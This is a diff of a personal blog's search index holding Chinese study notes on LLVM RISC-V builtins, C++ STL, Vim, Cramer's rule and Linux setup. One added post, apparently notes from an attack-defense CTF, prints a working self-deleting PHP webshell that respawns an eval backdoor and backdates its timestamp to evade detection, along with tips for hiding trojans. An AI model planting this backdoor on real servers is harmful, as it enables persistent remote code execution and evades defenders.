@@ -1,6 +1,32 @@
 <?xml version="1.0" encoding="utf-8"?>
 <search>
   <entry>
+    <title>第一次AWD</title>
+    <url>/2021/09/06/12599/</url>
+    <content><![CDATA[1.迅速使用winscp下载全部站，常见的路径为&#x2F;var&#x2F;www&#x2F;、&#x2F;app
+使用d盾扫描，看一下哪个手快的大佬先行getshell
+或者查看最近修改的文件
+白嫖大佬在各个靶机里的木马，连接上找flag
+2查看当前cms的版本，搜索相关漏洞
+3不死马：
+&lt;?php ignore_user_abort(true);set_time_limit(0);unlink(__FILE__); $file = &#x27;fla2.php&#x27;;$code = &#x27;&lt;?php if(md5($_GET[&quot;pass&quot;])==&quot;1a1dc91c907325c69271ddf0c944bc72&quot;)&#123;@eval($_POST[a]);&#125; ?&gt;&#x27;; while (1)&#123; &lt;br&gt; file_put_contents($file,$code); system(&#x27;touch -m -d &quot;2018-12-01 09:10:12&quot; .fla2.php&#x27;); usleep(5000); &#125; ?&gt;
+
+ignore_user_abort(true);函数设置与客户机断开是否会终止脚本的执行。这里设置为true则忽略与用户的断开，即使与客户机断开脚本仍会执行。
+set_time_limit()函数设置脚本最大执行时间。这里设置为0，即没有时间方面的限制。
+unlink(__FILE__)删除文件本身，以起到隐蔽自身的作用。
+while循环内每隔usleep(5000)即写新的后门文件
+system()执行的命令用于修改文件的创建或修改时间，可以绕过“find –name ‘*.php’ –mmin -10”命令检测最近10分钟修改或新创建的PHP文件，但不一定有用，可选。
+
+蚁剑?pass&#x3D;pass连接，密码a，执行时删除本体存在于内存中
+相关文章可查看不死马_a674212706的博客-CSDN博客
+4 kill -9 pid可杀除一般进程
+5 木马文件配合404页面容易被忽略
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
     <title>Hello World</title>
     <url>/2021/01/01/16107/</url>
     <content><![CDATA[
@@ -163,6 +189,101 @@ SISX文件(symbian平
       </categories>
   </entry>
   <entry>
+    <title>P-built-in记录</title>
+    <url>/2025/10/24/20260424/</url>
+    <content><![CDATA[目标：添加一个builtin函数转换为LLVM IR中的intrinsics，进一步在IR把 call @llvm.riscv.xxx进入DAG，后端根据TableGen文件的生成的描述定义进行模式匹配，选择正确的指令与编码。
+C / builtin  定义builtin函数  ↓Clang Sema  范围检测，参数类型和个数检测  ↓Clang CodeGen (CGBuiltin.cpp)  ↓LLVM IR (llvm.riscv.xxx)  ↓LLVM IR 优化  ↓SelectionDAG 构建  ↓RISCVISelLowering (可选)  ↓DAG → DAG 指令选择  ↓RISCV MCInst  ↓Asm / Obj
+前置知识：
+builtin 和 intrinsic 区别？
+builtin是高级语言级别
+__builtin_riscv_ksllw(a, 7);
+intrinsic 是 IR 级别
+i64 @llvm.riscv.ksllw.i64.i32(i64 %a, i32 7)
+其中，第一个i64是输出类型，.i64.i32是两个输入类型在LLVM中，Builtins的TableGen是单独的RISCV作为最顶层单独生成
+clang/include/clang/Basic/BuiltinsRISCV.td
+----&gt; include “clang/Basic/BuiltinsRISCV/BuiltinsRISCVAndesP.td”
+而Intrinsics则是由总的Target一层一层include下来
+llvm/include/llvm/Target/Target.td:15  ----&gt;  llvm/include/llvm/IR/Intrinsics.td:2771  ----&gt; include &quot;llvm/IR/IntrinsicsRISCV.td&quot; 
+Target:
+对builtin function的检查：
+clang/lib/Basic/BuiltinTargetFeatures.h
+这个文件原是fix has_builtin function相关，检查builtin和target的对应情况，可以用来参考正确的格式。
+Target:
+能够支持’,'(and), ‘|’(or), and ‘()’ 的组合。默认情况下，“,”的优先级高于“|”
+E.g:
+A,B|C
+A,B|C means the builtin function requires (A and B), or (A and C).
+格式：FeaturesList不能包含空格，括号必须成对出现，例如
+(lldb) p FeatureList(llvm::StringRef)  (Data = &quot;p095b|zp054b|zp053b|zp052b&quot;, Length = 27)
+TableGen
+TableGen 的语法大致基于 C++ 模板，区别于OOP的是，TableGen字段的值是不可变的。其主要作用有：描述指令选择规则描述调度信息声明IR属性
+LLVM 子系统选项 (e.g. Clang’s compiler flags).
+TableGen 文件由两个关键部分组成：“classes”和“definitions”，两者都被视为“records”
+TableGen definitions是“record”的具体形式。这些通常没有任何未定义的值，并用 ’ def’ 关键字标记。如：
+def add64 : RISCVBuiltin&lt;&quot;long int(long int, long int)&quot;&gt;;
+multiclasses 是一组同时实例化的抽象记录。每个实例化可能导致多个 TableGen 定义。如果multiclass继承自另一个multiclass，则子多类中的定义将成为当前multiclass的一部分，就好像它们是在当前multiclass中声明的一样。
+defm ksllw     : RVPBinaryAABIntrinsics;
+BUILTIN简介参考文件位置clang/include/clang/Basic/Builtins.def
+定义
+clang/include/clang/Basic/BuiltinsRISCV.def
+#if defined(BUILTIN) &amp;&amp; !defined(TARGET_BUILTIN)#define TARGET_BUILTIN(ID, TYPE, ATTRS, FEATURE) BUILTIN(ID, TYPE, ATTRS)        #endifTARGET_BUILTIN(__builtin_riscv_add8, &quot;ULiULiULi&quot;, &quot;&quot;, RVZP)
+其中TARGET_BUILTIN是一个宏，有多处定义，不同地方的用处不同所使用的东西也不同，所以.td的class builtin会有一个开关要不要取消宏
+ID：builtin函数
+TYPE：&quot;ULiULiULi&quot;输出，输入，输入。非浮点计算函数可以简单的把i看作分割符区分。此处表示
+unsigned long int __builtin_riscv_add8(unsigned long int , unsigned long int )
+对应白皮书中的uintXLEN_t __rv__add8(uintXLEN_t a, uintXLEN_t b);
+有符号e.g: SLLiSLLiSLLi
+需要注意的是，uintXLEN_t 会根据target-triples(What the Hell Is a Target Triple? · mcyoung)变化，可以根据其sizeof选择long int，固定int32只需要单个int，固定int64选择long long int
+RV32:
+sizeof(long long int) = 8 bytes  (64 bits)
+sizeof(long int) = 4 bytes  (32 bits)
+sizeof(int) = 4 bytes  (32 bits)
+RV64:
+sizeof(long long int) = 8 bytes  (64 bits)
+sizeof(long int) = 8 bytes  (64 bits)
+sizeof(int) = 4 bytes  (32 bits)
+(lldb) p  getAndFeatures(FS.CurFeaturesList)(clang::Builtin::TargetFeatures::FeatureListStatus) &#123;  HasFeatures = false  CurFeaturesList = (Data = &quot;zp053b|zp052b&quot;, Length = 13)&#125;
+ATTRS 函数的签名、类型和属性具体可查看clang/include/clang/Basic/Builtins.def
+例如&quot;nc&quot;为：
+n -&gt; nothrow
+c -&gt; const
+FEATURE let 用于设置 Features 属性的值。
+#if defined(BUILTIN) &amp;&amp; !defined(TARGET_BUILTIN)define TARGET_BUILTIN(ID, TYPE, ATTRS, FEATURE) BUILTIN(ID, TYPE, ATTRS)#endif
+第二种方式
+clang/include/clang/Basic/BuiltinsRISCV/BuiltinsRISCVAndesP.td
+let Features = &quot;zp095b|zp054b|zp053b|zp052b&quot; in &#123;  def add8  : RISCVBuiltin&lt;&quot;unsigned long int(unsigned long int, unsigned long int)&quot;&gt;;&#125; // Features = &quot;zp095b|zp054b|zp053b|zp052b&quot;
+Class RISCVBuiltin:
+可以看到，使用__builtin_riscv_ + Name 拼接函数名，prototype包括返回类型和参数信息，Feature已在let批量添加
+class RISCVBuiltin&lt;string prototype, string features = &quot;&quot;&gt; : TargetBuiltin &#123;  let Spellings = [&quot;__builtin_riscv_&quot; # NAME];  let Prototype = prototype;  let Features = features;&#125;
+Class TargetBuiltin:
+class TargetBuiltin : Builtin &#123;  string Features = &quot;&quot;;&#125;
+Class Builtin:
+class Builtin &#123;  list&lt;string&gt; Spellings;  list&lt;Attribute&gt; Attributes = [];  string Prototype;  string Namespace;  // On some platforms, some functions are actually macros. In that case we need  // to #undef them.  bit RequiresUndef = 0;&#125;
+这是另一种实现方式，使用.td文件实现，与.def实现的有什么区别？个人认为
+1.功能没有改变两者同为前端的builtin函数定义，.td文件使用TableGen， .def文件使用宏TARGET_BUILTIN 传入ID, TYPE, ATTRS, FEATURE参数，而RISCVBuiltin已经在 clang/include/clang/Basic/BuiltinsRISCV.td 内定义了一个TableGen类
+2.结果也没有改变
+TableGen经过llvm-tablegen生成.inc文件后，所有同类riscv builtin函数放置于llvm/tools/clang/include/clang/Basic/BuiltinsRISCV.inc文件，文件内标注List of builtins that Clang recognizes. Automatically generated file, do not edit! 从中可以找到
+TARGET_BUILTIN(__builtin_riscv_kabs32, &quot;ULiULi&quot;, &quot;&quot;, &quot;64bit,(zp095b|zp054b|zp053b|zp052b)&quot;)
+与宏实现一致。两者只是表达差异，如TableGen更声明式、结构化的语法，可以定义继承层次结构，会生成.inc文件include进去，而.def使用宏展开直接编译进llvm，后端见下一篇。
+ohters：
+let Predicates = [HasExtZprvsfextra095b, IsRV64] in &#123;def KSLLI32 : RVPShiftI5&lt;0b1000010, 0b010, &quot;kslli32&quot;&gt;,              Sched&lt;[WritePShift32, ReadPShift32]&gt;;&#125;let Predicates = [HasExtZprvsfextra095b, IsRV64] in &#123;def : RVPBinaryI5Pat&lt;KSLLI32, &quot;kslli32&quot;&gt;;&#125; // Predicates = [HasExtZprvsfextra095b, IsRV64]def : PatGprpImm&lt;riscv_kslli, KSLLI32, XVEI32VT, uimm5&gt;;
+参考：
+
+
+riscv 基础
+https://suda-morris.github.io/blog/cs/riscv.html
+
+
+SiFive series tutorials
+https://www.sifive.com/blog/all-aboard-part-0-introduction
+
+
+]]></content>
+      <categories>
+        <category>Compiler</category>
+      </categories>
+  </entry>
+  <entry>
     <title>谈谈如何变强</title>
     <url>/2026/03/21/20260321/</url>
     <content><![CDATA[很多时候，常常有一种感觉，认为自己在某一方面很菜，尤其是横向对比，看到大佬们展现出来的无论是专业能力，还是思维能力，似乎离我们很遥远，他们发出的光芒令我们自愧不如。
@@ -315,254 +436,9 @@ https://www.cnblogs.com/Five100Miles/p/12824942.html
       </categories>
   </entry>
   <entry>
-    <title>P-built-in记录</title>
-    <url>/2025/10/24/20260424/</url>
-    <content><![CDATA[目标：添加一个builtin函数转换为LLVM IR中的intrinsics，进一步在IR把 call @llvm.riscv.xxx进入DAG，后端根据TableGen文件的生成的描述定义进行模式匹配，选择正确的指令与编码。
-C / builtin  定义builtin函数  ↓Clang Sema  范围检测，参数类型和个数检测  ↓Clang CodeGen (CGBuiltin.cpp)  ↓LLVM IR (llvm.riscv.xxx)  ↓LLVM IR 优化  ↓SelectionDAG 构建  ↓RISCVISelLowering (可选)  ↓DAG → DAG 指令选择  ↓RISCV MCInst  ↓Asm / Obj
-前置知识：
-builtin 和 intrinsic 区别？
-builtin是高级语言级别
-__builtin_riscv_ksllw(a, 7);
-intrinsic 是 IR 级别
-i64 @llvm.riscv.ksllw.i64.i32(i64 %a, i32 7)
-其中，第一个i64是输出类型，.i64.i32是两个输入类型在LLVM中，Builtins的TableGen是单独的RISCV作为最顶层单独生成
-clang/include/clang/Basic/BuiltinsRISCV.td
-----&gt; include “clang/Basic/BuiltinsRISCV/BuiltinsRISCVAndesP.td”
-而Intrinsics则是由总的Target一层一层include下来
-llvm/include/llvm/Target/Target.td:15  ----&gt;  llvm/include/llvm/IR/Intrinsics.td:2771  ----&gt; include &quot;llvm/IR/IntrinsicsRISCV.td&quot; 
-Target:
-对builtin function的检查：
-clang/lib/Basic/BuiltinTargetFeatures.h
-这个文件原是fix has_builtin function相关，检查builtin和target的对应情况，可以用来参考正确的格式。
-Target:
-能够支持’,'(and), ‘|’(or), and ‘()’ 的组合。默认情况下，“,”的优先级高于“|”
-E.g:
-A,B|C
-A,B|C means the builtin function requires (A and B), or (A and C).
-格式：FeaturesList不能包含空格，括号必须成对出现，例如
-(lldb) p FeatureList(llvm::StringRef)  (Data = &quot;p095b|zp054b|zp053b|zp052b&quot;, Length = 27)
-TableGen
-TableGen 的语法大致基于 C++ 模板，区别于OOP的是，TableGen字段的值是不可变的。其主要作用有：描述指令选择规则描述调度信息声明IR属性
-LLVM 子系统选项 (e.g. Clang’s compiler flags).
-TableGen 文件由两个关键部分组成：“classes”和“definitions”，两者都被视为“records”
-TableGen definitions是“record”的具体形式。这些通常没有任何未定义的值，并用 ’ def’ 关键字标记。如：
-def add64 : RISCVBuiltin&lt;&quot;long int(long int, long int)&quot;&gt;;
-multiclasses 是一组同时实例化的抽象记录。每个实例化可能导致多个 TableGen 定义。如果multiclass继承自另一个multiclass，则子多类中的定义将成为当前multiclass的一部分，就好像它们是在当前multiclass中声明的一样。
-defm ksllw     : RVPBinaryAABIntrinsics;
-BUILTIN简介参考文件位置clang/include/clang/Basic/Builtins.def
-定义
-clang/include/clang/Basic/BuiltinsRISCV.def
-#if defined(BUILTIN) &amp;&amp; !defined(TARGET_BUILTIN)#define TARGET_BUILTIN(ID, TYPE, ATTRS, FEATURE) BUILTIN(ID, TYPE, ATTRS)        #endifTARGET_BUILTIN(__builtin_riscv_add8, &quot;ULiULiULi&quot;, &quot;&quot;, RVZP)
-其中TARGET_BUILTIN是一个宏，有多处定义，不同地方的用处不同所使用的东西也不同，所以.td的class builtin会有一个开关要不要取消宏
-ID：builtin函数
-TYPE：&quot;ULiULiULi&quot;输出，输入，输入。非浮点计算函数可以简单的把i看作分割符区分。此处表示
-unsigned long int __builtin_riscv_add8(unsigned long int , unsigned long int )
-对应白皮书中的uintXLEN_t __rv__add8(uintXLEN_t a, uintXLEN_t b);
-有符号e.g: SLLiSLLiSLLi
-需要注意的是，uintXLEN_t 会根据target-triples(What the Hell Is a Target Triple? · mcyoung)变化，可以根据其sizeof选择long int，固定int32只需要单个int，固定int64选择long long int
-RV32:
-sizeof(long long int) = 8 bytes  (64 bits)
-sizeof(long int) = 4 bytes  (32 bits)
-sizeof(int) = 4 bytes  (32 bits)
-RV64:
-sizeof(long long int) = 8 bytes  (64 bits)
-sizeof(long int) = 8 bytes  (64 bits)
-sizeof(int) = 4 bytes  (32 bits)
-(lldb) p  getAndFeatures(FS.CurFeaturesList)(clang::Builtin::TargetFeatures::FeatureListStatus) &#123;  HasFeatures = false  CurFeaturesList = (Data = &quot;zp053b|zp052b&quot;, Length = 13)&#125;
-ATTRS 函数的签名、类型和属性具体可查看clang/include/clang/Basic/Builtins.def
-例如&quot;nc&quot;为：
-n -&gt; nothrow
-c -&gt; const
-FEATURE let 用于设置 Features 属性的值。
-#if defined(BUILTIN) &amp;&amp; !defined(TARGET_BUILTIN)define TARGET_BUILTIN(ID, TYPE, ATTRS, FEATURE) BUILTIN(ID, TYPE, ATTRS)#endif
-第二种方式
-clang/include/clang/Basic/BuiltinsRISCV/BuiltinsRISCVAndesP.td
-let Features = &quot;zp095b|zp054b|zp053b|zp052b&quot; in &#123;  def add8  : RISCVBuiltin&lt;&quot;unsigned long int(unsigned long int, unsigned long int)&quot;&gt;;&#125; // Features = &quot;zp095b|zp054b|zp053b|zp052b&quot;
-Class RISCVBuiltin:
-可以看到，使用__builtin_riscv_ + Name 拼接函数名，prototype包括返回类型和参数信息，Feature已在let批量添加
-class RISCVBuiltin&lt;string prototype, string features = &quot;&quot;&gt; : TargetBuiltin &#123;  let Spellings = [&quot;__builtin_riscv_&quot; # NAME];  let Prototype = prototype;  let Features = features;&#125;
-Class TargetBuiltin:
-class TargetBuiltin : Builtin &#123;  string Features = &quot;&quot;;&#125;
-Class Builtin:
-class Builtin &#123;  list&lt;string&gt; Spellings;  list&lt;Attribute&gt; Attributes = [];  string Prototype;  string Namespace;  // On some platforms, some functions are actually macros. In that case we need  // to #undef them.  bit RequiresUndef = 0;&#125;
-这是另一种实现方式，使用.td文件实现，与.def实现的有什么区别？个人认为
-1.功能没有改变两者同为前端的builtin函数定义，.td文件使用TableGen， .def文件使用宏TARGET_BUILTIN 传入ID, TYPE, ATTRS, FEATURE参数，而RISCVBuiltin已经在 clang/include/clang/Basic/BuiltinsRISCV.td 内定义了一个TableGen类
-2.结果也没有改变
-TableGen经过llvm-tablegen生成.inc文件后，所有同类riscv builtin函数放置于llvm/tools/clang/include/clang/Basic/BuiltinsRISCV.inc文件，文件内标注List of builtins that Clang recognizes. Automatically generated file, do not edit! 从中可以找到
-TARGET_BUILTIN(__builtin_riscv_kabs32, &quot;ULiULi&quot;, &quot;&quot;, &quot;64bit,(zp095b|zp054b|zp053b|zp052b)&quot;)
-与宏实现一致。两者只是表达差异，如TableGen更声明式、结构化的语法，可以定义继承层次结构，会生成.inc文件include进去，而.def使用宏展开直接编译进llvm，后端见下一篇。
-ohters：
-let Predicates = [HasExtZprvsfextra095b, IsRV64] in &#123;def KSLLI32 : RVPShiftI5&lt;0b1000010, 0b010, &quot;kslli32&quot;&gt;,              Sched&lt;[WritePShift32, ReadPShift32]&gt;;&#125;let Predicates = [HasExtZprvsfextra095b, IsRV64] in &#123;def : RVPBinaryI5Pat&lt;KSLLI32, &quot;kslli32&quot;&gt;;&#125; // Predicates = [HasExtZprvsfextra095b, IsRV64]def : PatGprpImm&lt;riscv_kslli, KSLLI32, XVEI32VT, uimm5&gt;;
-参考：
-
-
-riscv 基础
-https://suda-morris.github.io/blog/cs/riscv.html
-
-
-SiFive series tutorials
-https://www.sifive.com/blog/all-aboard-part-0-introduction
-
-
-]]></content>
-      <categories>
-        <category>Compiler</category>
-      </categories>
-  </entry>
-  <entry>
     <title>Cramer&#39;s Rule</title>
     <url>/2026/09/08/20260908/</url>
-    <content><![CDATA[mjx-assistive-mml {
-          user-select: text !important;
-          clip: auto !important;
-          color: rgba(0,0,0,0);
-        }
-        
-mjx-container[jax="SVG"] {
-  direction: ltr;
-}
-
-mjx-container[jax="SVG"] > svg {
-  overflow: visible;
-  min-height: 1px;
-  min-width: 1px;
-}
-
-mjx-container[jax="SVG"] > svg a {
-  fill: blue;
-  stroke: blue;
-}
-
-mjx-assistive-mml {
-  position: absolute !important;
-  top: 0px;
-  left: 0px;
-  clip: rect(1px, 1px, 1px, 1px);
-  padding: 1px 0px 0px 0px !important;
-  border: 0px !important;
-  display: block !important;
-  width: auto !important;
-  overflow: hidden !important;
-  -webkit-touch-callout: none;
-  -webkit-user-select: none;
-  -khtml-user-select: none;
-  -moz-user-select: none;
-  -ms-user-select: none;
-  user-select: none;
-}
-
-mjx-assistive-mml[display="block"] {
-  width: 100% !important;
-}
-
-mjx-container[jax="SVG"][display="true"] {
-  display: block;
-  text-align: center;
-  margin: 1em 0;
-}
-
-mjx-container[jax="SVG"][display="true"][width="full"] {
-  display: flex;
-}
-
-mjx-container[jax="SVG"][justify="left"] {
-  text-align: left;
-}
-
-mjx-container[jax="SVG"][justify="right"] {
-  text-align: right;
-}
-
-g[data-mml-node="merror"] > g {
-  fill: red;
-  stroke: red;
-}
-
-g[data-mml-node="merror"] > rect[data-background] {
-  fill: yellow;
-  stroke: none;
-}
-
-g[data-mml-node="mtable"] > line[data-line], svg[data-table] > g > line[data-line] {
-  stroke-width: 70px;
-  fill: none;
-}
-
-g[data-mml-node="mtable"] > rect[data-frame], svg[data-table] > g > rect[data-frame] {
-  stroke-width: 70px;
-  fill: none;
-}
-
-g[data-mml-node="mtable"] > .mjx-dashed, svg[data-table] > g > .mjx-dashed {
-  stroke-dasharray: 140;
-}
-
-g[data-mml-node="mtable"] > .mjx-dotted, svg[data-table] > g > .mjx-dotted {
-  stroke-linecap: round;
-  stroke-dasharray: 0,140;
-}
-
-g[data-mml-node="mtable"] > g > svg {
-  overflow: visible;
-}
-
-[jax="SVG"] mjx-tool {
-  display: inline-block;
-  position: relative;
-  width: 0;
-  height: 0;
-}
-
-[jax="SVG"] mjx-tool > mjx-tip {
-  position: absolute;
-  top: 0;
-  left: 0;
-}
-
-mjx-tool > mjx-tip {
-  display: inline-block;
-  padding: .2em;
-  border: 1px solid #888;
-  font-size: 70%;
-  background-color: #F8F8F8;
-  color: black;
-  box-shadow: 2px 2px 5px #AAAAAA;
-}
-
-g[data-mml-node="maction"][data-toggle] {
-  cursor: pointer;
-}
-
-mjx-status {
-  display: block;
-  position: fixed;
-  left: 1em;
-  bottom: 1em;
-  min-width: 25%;
-  padding: .2em .4em;
-  border: 1px solid #888;
-  font-size: 90%;
-  background-color: #F8F8F8;
-  color: black;
-}
-
-foreignObject[data-mjx-xml] {
-  font-family: initial;
-  line-height: normal;
-  overflow: visible;
-}
-
-mjx-container[jax="SVG"] path[data-c], mjx-container[jax="SVG"] use[data-c] {
-  stroke-width: 3;
-}
-
-g[data-mml-node="xypic"] path {
-  stroke-width: inherit;
-}
-
-.MathJax g[data-mml-node="xypic"] path {
-  stroke-width: inherit;
-}克拉默法则
+    <content><![CDATA[克拉默法则
 
 当系数行列式 
     D≠0
@@ -1285,17 +1161,6 @@ Java：Oracle、MySQL
       </categories>
   </entry>
   <entry>
-    <title>HTTP头</title>
-    <url>/2021/02/15/23694/</url>
-    <content><![CDATA[ If-Modified-Since：记录页面的最后修改时间。当客户端访问页面时，服务器会将页面最后修改时间通过 Last-Modified 标识由服务器发往客户端，客户端记录修改时间，再次请求本地存在的cache页面时，客户端会通过 If-Modified-Since 头将先前服务器端发过来的最后修改时间戳发送回去，服务器端通过这个时间戳判断客户端的页面是否是最新的，如果不是最新的，则返回新的内容，如果是最新的，则 返回 304 告诉客户端其本地 cache 的页面是最新的，于是客户端就可以直接从本地加载页面了，这样在网络上传输的数据就会大大减少，同时也减轻了服务器的负担。
-[Cache-Control max-age&#x3D;0]：Cache-Control no-cache — 强制每次请求直接发送给源服务器，而不经过本地缓存版本的校验。这对于需要确认认证应用很有用（可以和public结合使用），或者严格要求使用最新数据 的应用（不惜牺牲使用缓存的所有好处）
-Pragma 当”no-cache”出现在请求消息中时，应用程序应当向原始服务器推送此请求，即使它已经在上次请求时已经缓存了一份拷贝。这样将保证客户端能接收到最权威的回应。它也用来在客户端发现其缓存中拷贝不可用或过期时，对拷贝进行强制刷新。cache-controlmax-age&gt;0 时 直接从游览器缓存中 提取max-age&lt;&#x3D;0 时 向server 发送http 请求确认 ,该资源是否有修改有的话 返回200 ,无的话 返回304.
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
     <title>ESXI安装CentOS7无IP的解决方案</title>
     <url>/2021/02/13/24483/</url>
     <content><![CDATA[第一步：打开ens33网卡的配置： vi &#x2F;etc&#x2F;sysconfig&#x2F;network-scripts&#x2F;ifcfg-ens33
@@ -1304,6 +1169,173 @@ Pragma 当”no-cache”出现在请求消息中时，应用程序应当向原�
 ]]></content>
       <categories>
         <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>C++_STL</title>
+    <url>/2025/01/17/25010/</url>
+    <content><![CDATA[vector动态数组vector vc 
+vc.back()  返回最后一个元素
+vc.front(） 第一个元素
+swap()	交换两个Vector。
+push_back()	在Vector最后添加一个元素。
+pop_back()	它从向量中删除最后一个元素。
+empty()	判断Vector是否为空（返回true时为空）
+insert()	它将在指定位置插入新元素va.insert(va.begin()+1,1,4); 
+erase()	删除指定的元素
+resize()	它修改向量的大小。
+clear()	它从向量中删除所有元素。
+size()	返回Vector元素数量的大小。
+capacity()	返回vector所能容纳的元素数量(在不重新分配内存的情况下）
+assign()	它将新值分配给向量。
+operator&#x3D;()	它将新值分配给向量容器。
+operator	它访问指定的元素。
+end()	返回最末元素的迭代器(实指向最末元素的下一个位置)
+emplace()	它将在位置pos之前插入一个新元素。
+emplace_back()	它在末尾插入一个新元素。
+rend()	它指向向量的第一个元素之前的元素。
+rbegin()	它指向向量的最后一个元素。
+begin()	返回第一个元素的迭代器。
+max_size()	返回Vector所能容纳元素的最大数量（上限）。
+cend()	它指向量中的last-last-element。
+cbegin()	它指向量的第一个元素。
+crbegin()	它指的是向量的最后一个字符。
+crend()	它指的是向量的第一个元素之前的元素。
+data()	它将向量的数据写入数组。
+shrink_to_fit()	它减少了容量并使它等于向量的大小。
+stack 栈s.push(ele)	元素ele入栈，增加元素 
+s.pop()	移除栈顶元素
+s.top()	取得栈顶元素（但不删除）
+s.empty()	检测栈内是否为空，空为真 
+s.size()	返回栈内元素的个数
+queue 队列q.front()	返回队首元素
+q.back()	返回队尾元素 
+q.push(element)	尾部添加一个元素element 进队
+q.pop()	删除第一个元素 出队 
+q.size()	返回队列中元素个数，返回值类型unsigned int 
+q.empty()	判断是否为空，队列为空，返回true 
+deque双端队列#include
+deque dq;
+push_back(x)&#x2F;push_front(x)	把x插入队尾后&#x2F;队首
+back()&#x2F;front()	返回队尾 &#x2F; 队首元素
+pop_back() &#x2F; pop_front()	删除队尾 &#x2F; 队首元素 
+erase(iterator it)	删除双端队列中的某一个元素
+erase(iterator first,iterator last) 删除双端队列(first,last)的元素
+empty()	判断deque是否空
+size()	返回deque的元素数量 
+clear()	清空deque
+sort(q.begin(), q.end())  从小到大
+map影射std::map&lt;int,int&gt;::iterator it&#x3D;a.begin(); 迭代器
+myMap.insert(std::pair&lt;int, std::string&gt;(1, “one”));myMap.insert(std::make_pair(2, “two”));myMap[3] &#x3D; “three”; &#x2F;&#x2F; 使用索引操作符插入
+std::cout &lt;&lt; myMap[1] &lt;&lt; std::endl; &#x2F;&#x2F; 输出 “one”
+遍历 
+for (const auto &amp;pair : myMap) {    std::cout &lt;&lt; pair.first &lt;&lt; “: “ &lt;&lt; pair.second &lt;&lt; std::endl; }
+查找
+auto it &#x3D; myMap.find(2); if (it !&#x3D; myMap.end()) {    std::cout &lt;&lt; “Found: “ &lt;&lt; it-&gt;second &lt;&lt; std::endl; } else {    std::cout &lt;&lt; “Not found” &lt;&lt; std::endl; }
+删除
+myMap.erase(1); &#x2F;&#x2F; 删除键为1的元素
+算法accumulate	元素统计binary_search	二分查找copy	拷贝copy_backward	逆向拷贝copy_n	拷贝n个元素count	计数count_if	在特定条件下计数equal	判断两个区间相等与否ﬁll	填充元素ﬁll_n	填充元素n次ﬁnd	循环查找ﬁnd_if	循环查找符合特定条件元素ﬁnd_end	查找某个子序列的最后一次出现点ﬁnd_ﬁrst_of	查找某个元素首次出现点for_each	对区间内的每隔一元素实行某种操作is_heap	判断某区间是否为一个heapis_sorted	判断某区间是否已排序lexicographical_compare	以字典顺序进行比较max	获取最大值max_element	最大值所在位置merge	合并两个序列min	获取最小值min_element	最小值所在位置next_permutation	获取下一个排列组合pre_permutation	获取前一个排列组合partial_sort	局部排序partial_sum	局部求和partition	分割remove	删除某类元素remove_copy	删除某类元素并将结果拷贝到另一个容器中remove_if	有条件的删除某类元素replace	替换某类元素replace_if	有条件的替换reverse	反转序列sort	排序(不稳定)stable_partition	分割并保持元素的相对次序stable_sort	分割并保持相等元素的相对位置(稳定排序算法)unique	取出重复性元素make_heap	创建堆push_heap	堆插入pop_heap	堆删除sort_heap	堆排序
+迭代器&#x2F;&#x2F; vector中：typedef T* iterator;iterator begin();iterator end();find(v.beign(), v.end(), 5);
+&#x2F;&#x2F; list中typedef list_iterator&lt;T, T&amp;, T*&gt; iterator;iterator begin();iterator end();find(l.begin(), l.end(), 5);
+适配器template &lt; class T, class Container &#x3D; deque &gt;class stack { … };
+template &lt; class T, class Container &#x3D; deque &gt;class queue { … };
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Vim-Backup</title>
+    <url>/2025/01/26/25011/</url>
+    <content><![CDATA[VIM 
+q1 记录宏1 q停止记录
+ctrl+a 对数字进行加一操作。这里它会增加第二行中的数字
+ctrl+v 进入可视化块模式，允许用户选择一个文本块24l4jd$p
+​	24l4j 选择向右移动24次数，向下4行   kjhl
+​	d：删除（cut）高亮选中的块
+​	$：将光标移动到当前行的行尾。
+​	p：在光标位置之后粘贴之前删除的文本块
+vim .vimrc
+setlocal noswapfile “ 不要生成swap文件
+set bufhidden&#x3D;hide “ 当buffer被丢弃的时候隐藏它
+colorscheme evening “ 设定配色方案
+set number “ 显示行号
+set cursorline “ 突出显示当前行
+set ruler “ 打开状态栏标尺
+set shiftwidth&#x3D;2 “ 设定 &lt;&lt; 和 &gt;&gt; 命令移动时的宽度为 2
+set softtabstop&#x3D;2 “ 使得按退格键时可以一次删掉 2 个空格
+set tabstop&#x3D;2 “ 设定 tab 长度为 2
+set nobackup “ 覆盖文件时不备份
+set autochdir “ 自动切换当前目录为当前文件所在的目录
+set backupcopy&#x3D;yes “ 设置备份时的行为为覆盖
+set hlsearch “ 搜索时高亮显示被找到的文本
+set noerrorbells “ 关闭错误信息响铃
+set novisualbell “ 关闭使用可视响铃代替呼叫
+set t_vb&#x3D; “ 置空错误铃声的终端代码
+set matchtime&#x3D;2 “ 短暂跳转到匹配括号的时间
+set magic “ 设置魔术
+set smartindent “ 开启新行时使用智能自动缩进
+set backspace&#x3D;indent,eol,start “ 不设定在插入状态无法用退格键和 Delete 键删除回车符
+set cmdheight&#x3D;1 “ 设定命令行的行数为 1
+set laststatus&#x3D;2 “ 显示状态栏 (默认值为 1, 无法显示状态栏)
+set statusline&#x3D;\ %&lt;%F[%1*%M%*%n%R%H]%&#x3D;\ %y\ %0(%{&amp;fileformat}\ %{&amp;encoding}\ Ln\ %l,\ Col\ %c&#x2F;%L%) “ 设置在状态行显示的信息
+set foldenable “ 开始折叠
+set foldmethod&#x3D;syntax “ 设置语法折叠
+set foldcolumn&#x3D;0 “ 设置折叠区域的宽度
+setlocal foldlevel&#x3D;1 “ 设置折叠层数为 1
+nnoremap  @&#x3D;((foldclosed(line(‘.’)) &lt; 0) ? ‘zc’ : ‘zo’) “ 用空格键来开关折叠
+~&#x2F;.vim&#x2F;autoload&#x2F;它是一个非常重要的目录，尽管听起来比实际复杂。简而言之，它里面放置的是当你真正需要的时候才被自动加载运行的文件，而不是在vim启动时就加载。
+~&#x2F;.vim&#x2F;colors&#x2F;是用来存放vim配色方案的。
+~&#x2F;.vim&#x2F;plugin&#x2F;存放的是每次启动vim都会被运行一次的插件，也就是说只要你想在vim启动时就运行的插件就放在这个目录下。我们可以放从vim-plug官方下载下来的插件.vim
+~&#x2F;.vim&#x2F;syntax&#x2F;语法描述脚本。我们放有关文本（比如c语言）语法相关的插件
+~&#x2F;.vim&#x2F;doc&#x2F;为插件放置文档的地方。例如:help的时候可以用到。
